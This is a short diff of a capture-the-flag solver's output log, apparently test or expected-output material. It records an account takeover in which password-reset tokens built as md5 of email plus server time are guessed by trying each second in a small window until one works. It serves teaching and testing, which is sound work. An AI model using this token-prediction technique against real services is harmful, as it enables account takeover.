@@ -1,8 +1,8 @@
 [*] Learn the token format from our own account (in a real CTF: register, request a reset, look at the emailed link). Here the source tells us md5(email + int(time))
     request: {'message': 'If the account exists, a reset link was emailed.'}
-[*] Server time is within [1797014117, 1797014121] - try each second
-    ts=1797014117 token=62644a4eb20d... -> 400
-    ts=1797014118 token=a8fa3089e20e... -> 400
-    ts=1797014119 token=8990dd530137... -> 200
+[*] Server time is within [1797047996, 1797048000] - try each second
+    ts=1797047996 token=b3260d975c5a... -> 400
+    ts=1797047997 token=431c7ecc1d39... -> 400
+    ts=1797047998 token=f6d1a1f7a30f... -> 200
     login: {'flag': 'FLAG{time_is_not_a_secret}'}
 [+] FLAG: FLAG{time_is_not_a_secret}
